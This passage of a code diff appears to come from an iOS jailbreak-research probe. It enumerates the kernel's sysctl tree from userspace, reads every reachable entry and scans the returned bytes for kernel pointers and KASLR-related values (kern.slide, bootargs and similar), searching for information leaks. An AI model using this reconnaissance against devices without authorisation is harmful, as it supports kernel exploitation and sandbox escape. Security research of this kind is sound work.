+            // The high range is NOT arbitrary: bsd/sys/sysctl.h sets OID_AUTO_START to
+            // 100, and every top-level node registered with OID_AUTO (security, debug's
+            // auto siblings, anything a kext or a newer subsystem adds) is numbered from
+            // there upward. JB88 already observed security == 101. 100..110 would be a
+            // guess at how many have been allocated on this build; 100..127 costs 34
+            // extra probes and removes the guess.
+            NSMutableArray *b89_seeds = [NSMutableArray array];
+            for (int b89_s1 = 0; b89_s1 <= 12; b89_s1++) { [b89_seeds addObject:@[@(b89_s1)]]; }
+            for (int b89_s2 = 100; b89_s2 <= 127; b89_s2++) { [b89_seeds addObject:@[@(b89_s2)]]; }
+
+            NSMutableArray *b89_parents = [NSMutableArray array];
+
+            // ---- depth 1 ----
+            for (NSUInteger b89_si = 0; b89_si < [b89_seeds count]; b89_si++) {
+                if (isr_stopped()) { b89_stoppedEarly = 1; break; }
+                if (b89_cands >= (long)b89_MAX_PROBES) { b89_probeCapHit = 1; break; }
+                @autoreleasepool {
+                    NSArray *b89_path = [b89_seeds objectAtIndex:b89_si];
+                    NSDictionary *b89_r = b89_probeOID(b89_path);
+                    if (b89_r != nil && [b89_r[@"resolved"] boolValue]) {
+                        [b89_resolved addObject:b89_r];
+                        b89_emitRaw([NSString stringWithFormat:@"JB89-B: top-level %@ = %@ kind=0x%08x",
+                                     b89_oidText(b89_path), b89_r[@"name"],
+                                     [b89_r[@"kind"] unsignedIntValue]]);
+                        if (!b89_haveOidfmt || [b89_r[@"isnode"] boolValue]) {
+                            [b89_parents addObject:b89_r];
+                        }
+                    }
+                }
+            }
+            b89_depthReached = 1;
+            b89_emitRaw([NSString stringWithFormat:@"JB89-B: depth 1 done: %lu top-level OIDs, %lu descendable",
+                         (unsigned long)[b89_resolved count], (unsigned long)[b89_parents count]]);
+
+            // ---- depths 2..MAX_DEPTH ----
+            for (int b89_d = 2; b89_d <= (int)b89_MAX_DEPTH; b89_d++) {
+                if (isr_stopped()) { b89_stoppedEarly = 1; break; }
+                if (b89_probeCapHit) { break; }
+                if ([b89_parents count] == 0) { break; }
+                NSMutableArray *b89_next = [NSMutableArray array];
+
+                for (NSUInteger b89_pi = 0; b89_pi < [b89_parents count]; b89_pi++) {
+                    if (isr_stopped()) { b89_stoppedEarly = 1; break; }
+                    if (b89_cands >= (long)b89_MAX_PROBES) { b89_probeCapHit = 1; break; }
+                    NSDictionary *b89_parEnt = [b89_parents objectAtIndex:b89_pi];
+                    NSArray  *b89_par   = b89_parEnt[@"mib"];
+                    NSString *b89_pname = b89_parEnt[@"name"];
+                    if (b89_par == nil) { continue; }
+                    if (b89_pname == nil) { b89_pname = @""; }
+                    int b89_missRun = 0;
+                    int b89_shadow  = 0;
+                    int b89_found   = 0;
+                    int b89_p1Max   = -1;      // highest child index probed in 0..99
+                    int b89_p2Max   = -1;      // highest child index probed in 100..MAX
+                    int b89_parLeaf = 0;       // EISDIR: the parent is a leaf, no children
+                    int b89_parStop = 0;       // probe cap or user stop
+
+                    // R1. TWO PHASES, each with its own miss budget: a node whose children
+                    // are all OID_AUTO starts at 100 with nothing below it, and a single
+                    // dense scan from 0 would prune at child 24 and miss the entire
+                    // subtree. security.mac is the proof case: `mac` is child 100 of
+                    // `security`, and `sandbox` is child 122 of `mac`.
+                    for (int b89_ph = 0; b89_ph < 2 && !b89_parStop && !b89_parLeaf; b89_ph++) {
+                        int b89_cFrom = (b89_ph == 0) ? 0 : (int)b89_OID_AUTO_START;
+                        int b89_cTo   = (b89_ph == 0) ? (int)b89_OID_AUTO_START : (int)b89_MAX_CHILD;
+                        b89_missRun = 0;
+                        b89_shadow  = 0;
+
+                        for (int b89_c = b89_cFrom; b89_c < b89_cTo; b89_c++) {
+                            if (isr_stopped()) { b89_stoppedEarly = 1; b89_parStop = 1; break; }
+                            if (b89_cands >= (long)b89_MAX_PROBES) { b89_probeCapHit = 1; b89_parStop = 1; break; }
+                            if (b89_missRun >= b89_missCap) { b89_missPrunes++; break; }
+                            if (b89_shadow >= (int)b89_SHADOW_RUN) { b89_shadowPrunes++; break; }
+                            if (b89_ph == 0) { b89_p1Max = b89_c; } else { b89_p2Max = b89_c; }
+                            @autoreleasepool {
+                                NSArray *b89_cp = [b89_par arrayByAddingObject:@(b89_c)];
+                                NSDictionary *b89_r = b89_probeOID(b89_cp);
+                                if (b89_r != nil && [b89_r[@"resolved"] boolValue]) {
+                                    b89_missRun = 0;
+                                    b89_shadow  = 0;
+                                    b89_found++;
+                                    if (b89_ph == 1) { b89_autoPhaseHits++; }
+                                    if ([b89_resolved count] < (NSUInteger)b89_MAX_INVENTORY) {
+                                        [b89_resolved addObject:b89_r];
+                                    }
+                                    if (b89_d < (int)b89_MAX_DEPTH &&
+                                        (!b89_haveOidfmt || [b89_r[@"isnode"] boolValue])) {
+                                        [b89_next addObject:b89_r];
+                                    }
+                                } else {
+                                    b89_missRun++;
+                                    if (b89_r != nil && [b89_r[@"fmtok"] boolValue]) { b89_shadow++; }
+                                    if (b89_r != nil && [b89_r[@"fmterr"] intValue] == EISDIR) {
+                                        b89_parLeaf = 1;   // parent is a leaf: no children at all
+                                    }
+                                }
+                            }
+                            // R6: EISDIR prunes on its OWN counter and breaks directly, so
+                            // it no longer also inflates b89_prune_missrun.
+                            if (b89_parLeaf) { b89_eisdirPrunes++; break; }
+                        }
+                    }
+
+                    // Sparse sweep, applied ONLY under net.*: XNU registers protocol
+                    // sub-nodes by IANA protocol number (net.inet.tcp == 6,
+                    // net.inet.raw == 255), so the dense miss-run prune provably stops
+                    // before esp(50), ah(51), pim(103), ipcomp(108) and raw(255). Every
+                    // other subtree in the MIB is densely numbered, so the sweep is not
+                    // run elsewhere and costs nothing there. The skip test consults the
+                    // per-phase coverage bounds, not one global maximum: with two phases
+                    // a high b89_p2Max would otherwise falsely suppress 50 and 51, which
+                    // phase 1 never reached.
+                    if (!isr_stopped() && !b89_probeCapHit && !b89_parLeaf && b89_found > 0) {
+                        if ([b89_pname hasPrefix:@"net"]) {
+                            int b89_sweep[12] = { 25, 33, 41, 50, 51, 58, 89, 103, 108, 132, 136, 255 };
+                            for (int b89_wi = 0; b89_wi < 12; b89_wi++) {
+                                if (isr_stopped()) { b89_stoppedEarly = 1; break; }
+                                if (b89_cands >= (long)b89_MAX_PROBES) { b89_probeCapHit = 1; break; }
+                                if (b89_sweep[b89_wi] < (int)b89_OID_AUTO_START &&
+                                    b89_sweep[b89_wi] <= b89_p1Max) { continue; }
+                                if (b89_sweep[b89_wi] >= (int)b89_OID_AUTO_START &&
+                                    b89_sweep[b89_wi] <= b89_p2Max) { continue; }
+                                @autoreleasepool {
+                                    NSArray *b89_cp = [b89_par arrayByAddingObject:@(b89_sweep[b89_wi])];
+                                    NSDictionary *b89_r = b89_probeOID(b89_cp);
+                                    if (b89_r != nil && [b89_r[@"resolved"] boolValue]) {
+                                        b89_sweepHits++;
+                                        if ([b89_resolved count] < (NSUInteger)b89_MAX_INVENTORY) {
+                                            [b89_resolved addObject:b89_r];
+                                        }
+                                        if (b89_d < (int)b89_MAX_DEPTH &&
+                                            (!b89_haveOidfmt || [b89_r[@"isnode"] boolValue])) {
+                                            [b89_next addObject:b89_r];
+                                        }
+                                        b89_emit([NSString stringWithFormat:@"JB89-B: sparse sweep found %@ at %@",
+                                                  b89_r[@"name"], b89_oidText(b89_cp)]);
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+
+                b89_depthReached = b89_d;
+                b89_parents = b89_next;
+                NSString *b89_dl = [NSString stringWithFormat:@"JB89-B: depth %d done: total resolved=%lu probes=%ld auto_range_hits=%ld next_parents=%lu",
+                                    b89_d, (unsigned long)[b89_resolved count], b89_probed,
+                                    b89_autoPhaseHits, (unsigned long)[b89_parents count]];
+                b89_emitRaw(b89_dl);
+                results[@"b89_partial_named"]  = @(b89_named);
+                results[@"b89_partial_probed"] = @(b89_probed);
+                results[@"b89_partial_cands"]  = @(b89_cands);
+                isr_checkpoint(@"JB89-followup-checkpoint.json", results);
+            }
+        } else if (b89_haveN2O) {
+            // -------------------------------------------------------------------------
+            // FALLBACK STRATEGY: {0,1} NAME returned no data, so the OID space cannot be
+            // resolved to names at all. Enumerate by NAME instead — sysctlnametomib()
+            // rides on {0,3}, which the census just confirmed, so each name that is
+            // registered comes back as a MIB that STEP 3 can then read.
+            // -------------------------------------------------------------------------
+            b89_strategy = @"NAME_LIST";
+            b89_emitRaw(@"JB89-B: --- STEP 2: strategy NAME_LIST ({0,1} NAME gave no data, {0,3} works) ---");
+            b89_emitRaw(@"JB89-B: OID->name resolution is impossible; running a built-in name list through sysctlnametomib");
+
+            static const char * const b89_nameList[] = {
+                "kern.ostype", "kern.osrelease", "kern.osrevision", "kern.version",
+                "kern.maxvnodes", "kern.maxproc", "kern.maxfiles", "kern.argmax",
+                "kern.securelevel", "kern.hostname", "kern.hostid", "kern.clockrate",
+                "kern.posix1version", "kern.ngroups", "kern.job_control", "kern.saved_ids",
+                "kern.boottime", "kern.nisdomainname", "kern.maxpartitions", "kern.kdebug",
+                "kern.update", "kern.osreldate", "kern.ntp_pll", "kern.bootfile",
+                "kern.maxfilesperproc", "kern.maxprocperuid", "kern.dumpdev", "kern.ipc",
+                "kern.usrstack", "kern.logsigexit", "kern.symfile", "kern.procargs",
+                "kern.netboot", "kern.sysv", "kern.affinity", "kern.classic_handler",
+                "kern.aiomax", "kern.aioprocmax", "kern.aiothreads", "kern.procargs2",
+                "kern.corefile", "kern.coredump", "kern.sugid_coredump", "kern.delayterm",
+                "kern.shreg_private", "kern.low_pri_window", "kern.low_pri_delay",
+                "kern.posix", "kern.usrstack64", "kern.nx", "kern.tfp", "kern.procname",
+                "kern.threadname", "kern.speculative_reads_disabled", "kern.osvariant_status",
+                "kern.bootargs", "kern.bootsessionuuid", "kern.uuid", "kern.slide",
+                "kern.kernel_slide", "kern.osproductversion", "kern.osversion",
+                "kern.osbuildconfig", "kern.iossupportversion", "kern.hv_support",
+                "kern.secure_kernel", "kern.willuserspacereboot", "kern.progressmeter",
+                "kern.wake_abs_time", "kern.sleep_abs_time", "kern.boottime_usec",
+                "kern.monotonicclock", "kern.monotonicclock_usecs", "kern.num_files",
+                "kern.num_vnodes", "kern.num_tasks", "kern.num_threads", "kern.num_taskthreads",
+                "kern.stack_size", "kern.stack_depth_max", "kern.thread_groups_supported",
+                "kern.proc_rsr_in_progress", "kern.ipc_portbt", "kern.singleuser",
+                "kern.minimalboot", "kern.dtrace", "kern.task_exc_guard_default",
+                "kern.grade_binary", "kern.memorystatus_level", "kern.zleak_active",
+                "kern.waketime", "kern.timer_coalescing_enabled", "kern.pthread_mutex_default_policy",
+                "kern.sched", "kern.preheat_max_bytes", "kern.entropy", "kern.cs_debug",
+                "kern.trial_treatment_id", "kern.trial_experiment_id", "kern.trial_deployment_id",
+                "hw.machine", "hw.model", "hw.ncpu", "hw.byteorder", "hw.physmem",
+                "hw.usermem", "hw.pagesize", "hw.disknames", "hw.diskstats", "hw.epoch",
+                "hw.floatingpoint", "hw.machinearch", "hw.vectorunit", "hw.busfrequency",
+                "hw.cpufrequency", "hw.cachelinesize", "hw.l1icachesize", "hw.l1dcachesize",
+                "hw.l2settings", "hw.l2cachesize", "hw.l3settings", "hw.l3cachesize",
+                "hw.tbfrequency", "hw.memsize", "hw.availcpu", "hw.targettype",
+                "hw.cputype", "hw.cpusubtype", "hw.cpufamily", "hw.cpusubfamily",
+                "hw.cpu64bit_capable", "hw.logicalcpu", "hw.logicalcpu_max",
+                "hw.physicalcpu", "hw.physicalcpu_max", "hw.packages", "hw.pagesize32",
+                "hw.osenvironment", "hw.ephemeral_storage", "hw.use_recovery_securityd",
+                "hw.serialdebugmode", "hw.nperflevels", "hw.perflevel0.physicalcpu",
+                "hw.perflevel0.logicalcpu", "hw.perflevel0.name", "hw.perflevel1.name",
+                "hw.optional.floatingpoint", "hw.optional.neon", "hw.optional.armv8_crc32",
+                "hw.optional.arm.FEAT_PAuth", "hw.optional.arm.FEAT_BTI",
+                "hw.optional.arm.FEAT_MTE", "hw.optional.arm64", "hw.features.allows_security_research",
+                "vm.loadavg", "vm.swapusage", "vm.page_free_count", "vm.page_free_wanted",
+                "vm.page_free_target", "vm.pagesize", "vm.page_pageable_internal_count",
+                "vm.page_pageable_external_count", "vm.compressor_mode", "vm.compressor_bytes_used",
+                "vm.swapfileprefix", "vm.shared_region_trace_level", "vm.shared_region_version",
+                "vm.shared_region_persistence", "vm.vm_page_cleaned_count",
+                "vm.memory_pressure", "vm.pressure_level", "vm.phantom_cache_enabled",
+                "vm.global_no_user_wire_amount", "vm.global_user_wire_limit",
+                "vm.user_wire_limit", "vm.footprint_suspend", "vm.vmtc_total",
+                "machdep.cpu.brand_string", "machdep.cpu.core_count", "machdep.cpu.thread_count",
+                "machdep.cpu.cores_per_package", "machdep.cpu.logical_per_package",
+                "machdep.cpu.family", "machdep.cpu.model", "machdep.cpu.stepping",
+                "machdep.cpu.vendor", "machdep.cpu.features", "machdep.cpu.feature_bits",
+                "machdep.virtual_address_size", "machdep.memmap", "machdep.pmap",
+                "machdep.vectors", "machdep.remotetime", "machdep.time_per_sec",
+                "security.mac", "security.mac.sandbox", "security.mac.max_slots",
+                "security.mac.posixsem_enforce", "security.mac.posixshm_enforce",
+                "security.mac.sysvmsg_enforce", "security.mac.sysvsem_enforce",
+                "security.mac.sysvshm_enforce", "security.mac.vm_enforce",
+                "security.mac.vnode_enforce", "security.mac.proc_enforce",
+                "security.mac.device_enforce", "security.mac.file_enforce",
+                "security.mac.iokit_enforce", "security.mac.pipe_enforce",
+                "security.mac.socket_enforce", "security.mac.system_enforce",
+                "security.mac.amfi.old_apis_enabled", "security.mac.qtn.user_approved_download",
+                "net.local.stream.sendspace", "net.local.dgram.maxdgram",
+                "net.inet.ip.forwarding", "net.inet.ip.ttl", "net.inet.ip.redirect",
+                "net.inet.ip.rtexpire", "net.inet.ip.maxfragpackets", "net.inet.ip.sourceroute",
+                "net.inet.icmp.maskrepl", "net.inet.icmp.timestamp", "net.inet.icmp.icmplim",
+                "net.inet.tcp.rfc1323", "net.inet.tcp.mssdflt", "net.inet.tcp.sendspace",
+                "net.inet.tcp.recvspace", "net.inet.tcp.keepidle", "net.inet.tcp.keepintvl",
+                "net.inet.tcp.pcblist", "net.inet.tcp.pcblist64", "net.inet.tcp.pcblistn",
+                "net.inet.udp.checksum", "net.inet.udp.maxdgram", "net.inet.udp.recvspace",
+                "net.inet.udp.pcblist", "net.inet.udp.pcblist64", "net.inet.udp.pcblistn",
+                "net.inet.raw.maxdgram", "net.inet.raw.recvspace",
+                "net.inet6.ip6.forwarding", "net.inet6.ip6.hlim", "net.inet6.ip6.accept_rtadv",
+                "net.inet6.icmp6.rediraccept", "net.inet6.icmp6.nd6_prune",
+                "net.link.generic.system.ifcount", "net.link.ether.inet.prune_intvl",
+                "net.routetable", "net.key.debug", "net.ndrv_multi_max_count",
+                "debug.lowpri_throttle_enabled", "debug.iokit", "debug.bpf_bufsize",
+                "vfs.generic.nfs.client.initialdowndelay", "vfs.generic.noremotehang",
+                "user.cs_path", "user.bc_base_max", "user.posix2_version",
+                "user.stream_max", "user.tzname_max"
+            };
+            int b89_nNames = (int)(sizeof(b89_nameList) / sizeof(b89_nameList[0]));
+            b89_emitRaw([NSString stringWithFormat:@"JB89-B: name list holds %d candidates", b89_nNames]);
+            b89_emitRaw(@"JB89-B: NOTE this is a keyhole, not a census: a name absent from the list is UNTESTED, never absent from the kernel");
+
+            for (int b89_li = 0; b89_li < b89_nNames; b89_li++) {
+                if (isr_stopped()) { b89_stoppedEarly = 1; break; }
+                if (b89_cands >= (long)b89_MAX_PROBES) { b89_probeCapHit = 1; break; }
+                @autoreleasepool {
+                    int b89_mib2[b89_OID_SLOTS];
+                    memset(b89_mib2, 0, sizeof(b89_mib2));
+                    size_t b89_mibN2 = (size_t)b89_CTL_MAXNAME;   // ELEMENT count, re-init every call
+                    errno = 0;
+                    int b89_mrc2 = sysctlnametomib(b89_nameList[b89_li], b89_mib2, &b89_mibN2);
+                    b89_probed++;
+                    b89_cands++;
+                    b89_n2oTried++;
+                    if (b89_mrc2 == 0 && b89_mibN2 > 0 && b89_mibN2 <= (size_t)b89_CTL_MAXNAME) {
+                        b89_n2oOk++;
+                        b89_named++;
+                        NSMutableArray *b89_path = [NSMutableArray array];
+                        for (size_t b89_k = 0; b89_k < b89_mibN2; b89_k++) {
+                            [b89_path addObject:@(b89_mib2[b89_k])];
+                        }
+                        NSString *b89_nm2 = [NSString stringWithUTF8String:b89_nameList[b89_li]];
+                        if (b89_nm2 == nil) { b89_nm2 = @"<non-utf8>"; }
+                        if ([b89_resolved count] < (NSUInteger)b89_MAX_INVENTORY) {
+                            [b89_resolved addObject:@{ @"resolved" : @(YES),
+                                                       @"name"     : b89_nm2,
+                                                       @"mib"      : [b89_path copy],
+                                                       @"kind"     : @(0u),
+                                                       @"haskind"  : @(NO),
+                                                       @"isnode"   : @(NO),
+                                                       @"fmtok"    : @(NO),
+                                                       @"fmterr"   : @(0),
+                                                       @"namerc"   : @(0),
+                                                       @"nameerr"  : @(0) }];
+                        }
+                    }
+                    if ((b89_cands % 32) == 0) { usleep(150); }   // watchdog yield
+                }
+            }
+            b89_emitRaw([NSString stringWithFormat:@"JB89-B: NAME_LIST resolved %ld of %ld names", b89_n2oOk, b89_n2oTried]);
+        } else {
+            // Neither NAME nor NAME2OID answers. No OID can be discovered, so STEP 3 has
+            // no subjects and the only honest output is the census itself.
+            b89_strategy = @"NO_ENUMERATION_POSSIBLE";
+            b89_emitRaw(@"JB89-B: --- STEP 2: BOTH {0,1} NAME and {0,3} NAME2OID returned no usable data ---");
+            b89_emitRaw(@"JB89-B: no OID can be discovered from userspace on this device; STEP 3 has no subjects");
+        }
+
+        results[@"b89_strategy"] = b89_strategy;
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: STEP 2 done: strategy=%@ resolved=%lu probes=%ld depth=%d cap_hit=%d stopped=%d",
+                     b89_strategy, (unsigned long)[b89_resolved count], b89_probed,
+                     b89_depthReached, b89_probeCapHit, b89_stoppedEarly]);
+
+        // =============================================================================
+        // STEP 3 — READ EVERY RESOLVED OID AND SCAN FOR KERNEL-SPACE WORDS
+        //
+        // No CTLTYPE_NODE skip and no CTLFLAG_RD gate, both of which were wrong in an
+        // earlier version:
+        //   * sysctl_root() never tests CTLFLAG_RD. Its EPERM paths are the write path
+        //     (newptr && !CTLFLAG_WR), the from_kernel path (!CTLFLAG_KERN),
+        //     CTLFLAG_EXPERIMENT and the suser write check. The RD gate is FreeBSD's.
+        //     newp is NULL and newlen 0 at every call site here, so no write path is
+        //     ever entered.
+        //   * a handler-backed CTLTYPE_NODE is exactly the kind of OID that marshals a
+        //     live kernel structure into a userspace buffer (kern.proc, *.pcblist,
+        //     vfs.generic.*), i.e. by a wide margin the likeliest place in the MIB for an
+        //     unsanitised kernel word. Read it.
+        // =============================================================================
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: --- STEP 3: reading %lu OIDs, 2048-byte buffer, stride-4 scan ---",
+                     (unsigned long)[b89_resolved count]]);
+
+        // Built once, not once per read: the loop below runs thousands of times.
+        NSArray *b89_huntPat = @[@"slide", @"kaslr", @"bootargs", @"uuid", @"kext",
+                                 @"panic", @"vm_kernel", @"stackshot", @"bootsession"];
+
+        for (NSUInteger b89_ri = 0; b89_ri < [b89_resolved count]; b89_ri++) {
+            if (isr_stopped()) { b89_stoppedEarly = 1; break; }
+            @autoreleasepool {
+                NSDictionary *b89_ent = [b89_resolved objectAtIndex:b89_ri];
+                NSArray  *b89_mibArr = b89_ent[@"mib"];
+                NSString *b89_nm     = b89_ent[@"name"];
+                if (b89_nm == nil) { b89_nm = @"<noname>"; }
+                NSUInteger b89_rn = [b89_mibArr count];
+
+                // ---- R4: hunted-name test, computed BEFORE the read and before every
+                // early exit (house rule 3: declared before the exits that use it).
+                // A DENIAL on a hunted name is the result for that name: JB88 measured
+                // kern.slide as EPERM, so its expected appearance here is in the denial
+                // record, not the read set. An earlier version tested for hunted names
+                // only on the success path, after the deny branch had already run
+                // `continue`, so a hunted denial could only survive inside b89_denyRec —
+                // hard-capped at 64 entries and filled with interior-node ENOENTs long
+                // before OID 1.182 is reached. That is the JB88 cap-hides-the-data
+                // failure exactly. Hunted names are now handled outside every cap on
+                // EVERY path: read, denied, and unreadable-by-construction.
+                BOOL b89_hunted = NO;
+                for (NSUInteger b89_hi = 0; b89_hi < [b89_huntPat count]; b89_hi++) {
+                    NSRange b89_hr = [b89_nm rangeOfString:[b89_huntPat objectAtIndex:b89_hi]
+                                                   options:NSCaseInsensitiveSearch];
+                    if (b89_hr.location != NSNotFound) { b89_hunted = YES; break; }
+                }
+
+                // The sysctl() syscall rejects namelen < 2 with EINVAL before any lookup
+                // happens, so a depth-1 OID is unreadable by construction, not denied.
+                // Counting it as a denial would be a false measurement.
+                if (b89_rn < 2 || b89_rn > (NSUInteger)b89_CTL_MAXNAME) {
+                    b89_shallow++;
+                    if (b89_hunted) {
+                        b89_huntUnreadable++;
+                        b89_emitRaw([NSString stringWithFormat:@"JB89-B: [HUNTED-UNREADABLE] %@ oid=%@ namelen=%lu rejected by the syscall, not by the sandbox",
+                                     b89_nm, b89_oidText(b89_mibArr), (unsigned long)b89_rn]);
+                    }
+                    continue;
+                }
+
+                // {0,0} is sysctl.debug. Reading it is not a read: its handler is
+                //     sysctl_sysctl_debug(...) {
+                //         lck_rw_lock_shared(&sysctl_geometry_lock);
+                //         sysctl_sysctl_debug_dump_node(&sysctl__children, 0);
+                //         lck_rw_done(&sysctl_geometry_lock); return ENOENT; }
+                // i.e. it walks the ENTIRE MIB and printf()s it into the kernel log,
+                // then fails. That is a write side effect with no return value, it would
+                // bury the device console mid-run, and it holds the geometry lock across
+                // the whole dump. Enumeration still REPORTS the OID; only the read is
+                // skipped, and the skip is counted rather than folded into a denial.
+                if ((b89_rn == 2 &&
+                     [[b89_mibArr objectAtIndex:0] intValue] == b89_META_ROOT &&
+                     [[b89_mibArr objectAtIndex:1] intValue] == 0) ||
+                    [b89_nm isEqualToString:@"sysctl.debug"]) {
+                    b89_skipDebug++;
+                    b89_emitRaw(@"JB89-B: skipping READ of {0,0} sysctl.debug (handler dumps the whole MIB to the kernel log)");
+                    continue;
+                }
+
+                int b89_rq[b89_OID_SLOTS];
+                memset(b89_rq, 0, sizeof(b89_rq));
+                for (NSUInteger b89_k = 0; b89_k < b89_rn; b89_k++) {
+                    b89_rq[b89_k] = [[b89_mibArr objectAtIndex:b89_k] intValue];
+                }
+
+                unsigned char b89_vb[b89_VAL_BUF];
+                memset(b89_vb, 0, sizeof(b89_vb));
+                size_t b89_vl = sizeof(b89_vb);     // RE-INIT before EVERY call
+                errno = 0;
+                int b89_rrc = sysctl(b89_rq, (u_int)b89_rn, b89_vb, &b89_vl, NULL, 0);
+                int b89_rerr = (b89_rrc == 0) ? 0 : errno;
+
+                if ((b89_ri % 64) == 0) { usleep(150); }   // watchdog yield (house rule 8)
+
+                if (b89_rrc != 0 && b89_rerr != ENOMEM) {
+                    if (b89_rerr == EPERM)       { b89_errEPERM++; }
+                    else if (b89_rerr == EACCES) { b89_errEACCES++; }
+                    else if (b89_rerr == ENOENT) { b89_errENOENT++; }
+                    else if (b89_rerr == EINVAL) { b89_errEINVAL++; }
+                    else if (b89_rerr == EISDIR) { b89_errEISDIR++; }
+                    else                         { b89_errOther++; }
+
+                    const char *b89_es = strerror(b89_rerr);
+                    NSString *b89_esS = b89_es ? [NSString stringWithUTF8String:b89_es] : nil;
+                    if (b89_esS == nil) { b89_esS = @"?"; }
+                    NSString *b89_denyLine = [NSString stringWithFormat:@"%@ oid=%@ errno=%d %@",
+                                              b89_nm, b89_oidText(b89_mibArr), b89_rerr, b89_esS];
+                    if (b89_hunted) {
+                        // Bypasses the 64-entry cap on purpose: this IS the result.
+                        b89_huntDenied++;
+                        [b89_denyRec addObject:b89_denyLine];
+                        NSString *b89_hdl = [NSString stringWithFormat:@"JB89-B: [HUNTED-DENIED] %@ oid=%@ errno=%d (%@)",
+                                             b89_nm, b89_oidText(b89_mibArr), b89_rerr, b89_esS];
+                        if (b89_huntLines < (long)b89_HUNT_CAP) {
+                            b89_huntLines++;
+                            b89_emitRaw(b89_hdl);
+                        } else {
+                            b89_huntSuppressed++;
+                        }
+                        if ([b89_huntRec count] < (NSUInteger)b89_MAX_HIT_REC) {
+                            [b89_huntRec addObject:b89_hdl];
+                        }
+                    } else if ([b89_denyRec count] < (NSUInteger)b89_MAX_DENY_REC) {
+                        [b89_denyRec addObject:b89_denyLine];
+                    }
+                    continue;
+                }
+
+                // ENOMEM: userland_sysctl() already copied out what fitted, and
+                // sys_sysctl()'s epilogue is `if ((error) && (error != ENOMEM)) return
+                // error;` followed by suulong(oldlenp, oldlen) — so *oldlenp holds the
+                // FULL required size, which can exceed the buffer. Clamp unconditionally
+                // before any byte of it is used as a length.
+                if (b89_rerr == ENOMEM) { b89_errENOMEM++; }
+                if (b89_vl > sizeof(b89_vb)) { b89_vl = sizeof(b89_vb); }
+                b89_read++;
+                if (b89_vl == 0) { b89_emptyReads++; }
+
+                unsigned int b89_kind = [b89_ent[@"kind"] unsignedIntValue];
+                if ([b89_ent[@"haskind"] boolValue]) {
+                    unsigned int b89_ct = b89_kind & (unsigned int)CTLTYPE;
+                    if (b89_ct == (unsigned int)CTLTYPE_NODE)        { b89_typeNode++; b89_nodes++; }
+                    else if (b89_ct == (unsigned int)CTLTYPE_INT)    { b89_typeInt++; b89_leaves++; }
+                    else if (b89_ct == (unsigned int)CTLTYPE_STRING) { b89_typeStr++; b89_leaves++; }
+                    else if (b89_ct == (unsigned int)CTLTYPE_QUAD)   { b89_typeQuad++; b89_leaves++; }
+                    else if (b89_ct == (unsigned int)CTLTYPE_OPAQUE) { b89_typeOpaque++; b89_leaves++; }
+                    else                                             { b89_typeOther++; }
+                    if ((b89_kind & (unsigned int)CTLFLAG_RD) == 0)  { b89_noRdFlag++; }
+                } else {
+                    b89_kindless++;
+                }
+
+                if ([b89_inventory count] < (NSUInteger)b89_MAX_INVENTORY) {
+                    [b89_inventory addObject:[NSString stringWithFormat:@"%@ oid=%@ kind=0x%08x len=%lu%@",
+                                              b89_nm, b89_oidText(b89_mibArr), b89_kind,
+                                              (unsigned long)b89_vl,
+                                              (b89_rerr == ENOMEM ? @" TRUNC" : @"")]];
+                }
+
+                // ---- R3: hunted names that DID read, logged OUTSIDE the detail cap ----
+                // The guard used to be `b89_vl > 0 && b89_vl <= 8`, which left the value
+                // at 0 for EVERY read longer than 8 bytes — kern.uuid (37 bytes),
+                // kern.bootargs, kern.bootsessionuuid and every hunted string or opaque
+                // blob — printing first8=0x0 in the one channel deliberately built to be
+                // uncapped, indistinguishable from a genuine zero. Copy the first EIGHT
+                // bytes, or all of them when there are fewer, and label the line with the
+                // count actually shown.
+                if (b89_hunted) {
+                    b89_huntRead++;
+                    uint64_t b89_hv = 0;
+                    size_t b89_hcopy = (b89_vl < 8) ? b89_vl : 8;
+                    if (b89_hcopy > 0) { memcpy(&b89_hv, b89_vb, b89_hcopy); }
+                    NSString *b89_hl = [NSString stringWithFormat:@"JB89-B: [HUNTED] %@ oid=%@ len=%lu first%lu=0x%llx",
+                                        b89_nm, b89_oidText(b89_mibArr), (unsigned long)b89_vl,
+                                        (unsigned long)b89_hcopy, (unsigned long long)b89_hv];
+                    if (b89_huntLines < (long)b89_HUNT_CAP) {
+                        b89_huntLines++;
+                        b89_emitRaw(b89_hl);
+                    } else {
+                        b89_huntSuppressed++;
+                    }
+                    if ([b89_huntRec count] < (NSUInteger)b89_MAX_HIT_REC) {
+                        [b89_huntRec addObject:b89_hl];
+                    }
+                }
+
+                // ---- stride-4 kernel-space scan -------------------------------------
+                // Stride 4, not 8. An 8-aligned-only scan cannot see a pointer stored at
+                // offset 4 of a struct — a uint32 field followed by a 64-bit pointer is
+                // the most common leaking layout — and it silently drops the trailing
+                // len%8 bytes. `off + 8 <= vl` keeps every read strictly inside b89_vb,
+                // and each read goes through memcpy into a uint64_t, so there is no
+                // unaligned-access UB. The extra window at vl-8 closes the tail whenever
+                // vl is not a multiple of 4; with that window, byte coverage is exhaustive
+                // for every vl >= 8 (verified exhaustively for vl 8..64 off-device).
+                // Worst case 511 windows for a 2048-byte leaf, pure userspace memory.
+                long b89_oidHits = 0;
+                long b89_oidLogged = 0;
+                size_t b89_off = 0;
+                int b89_tailDone = 0;
+                while (!b89_tailDone) {
+                    size_t b89_w;
+                    if (b89_off + 8 <= b89_vl) {
+                        b89_w = b89_off;
+                        b89_off += 4;
+                    } else {
+                        if (b89_vl >= 8 && (b89_vl % 4) != 0) { b89_w = b89_vl - 8; }
+                        else { break; }
+                        b89_tailDone = 1;
+                    }
+
+                    uint64_t b89_v = 0;
+                    memcpy(&b89_v, b89_vb + b89_w, 8);
+
+                    if (b89_v == 0xFFFFFFFFFFFFFFFFULL) {
+                        // -1 / all-ones padding. Counted, logged boundedly, never a hit.
+                        b89_allOnes++;
+                        if (b89_allOnes <= (long)b89_NOISE_CAP) {
+                            b89_emit([NSString stringWithFormat:@"JB89-B: [noise] all-ones in %@ at +%lu",
+                                      b89_nm, (unsigned long)b89_w]);
+                        }
+                        continue;
+                    }
+                    if ((b89_v >> 32) == 0xFFFFFFFFULL) {
+                        // Top 32 bits all ones. A sign-extended small negative int, not a
+                        // kernel address: the arm64e kernel map does not live at the very
+                        // top of the address space. Excluded from the hit count either
+                        // way, but a value whose low half is NOT a small negative is
+                        // recorded as a near hit rather than discarded silently.
+                        if ((uint32_t)b89_v >= 0xFFFF0000U) {
+                            b89_sext++;
+                            if (b89_sext <= (long)b89_NOISE_CAP) {
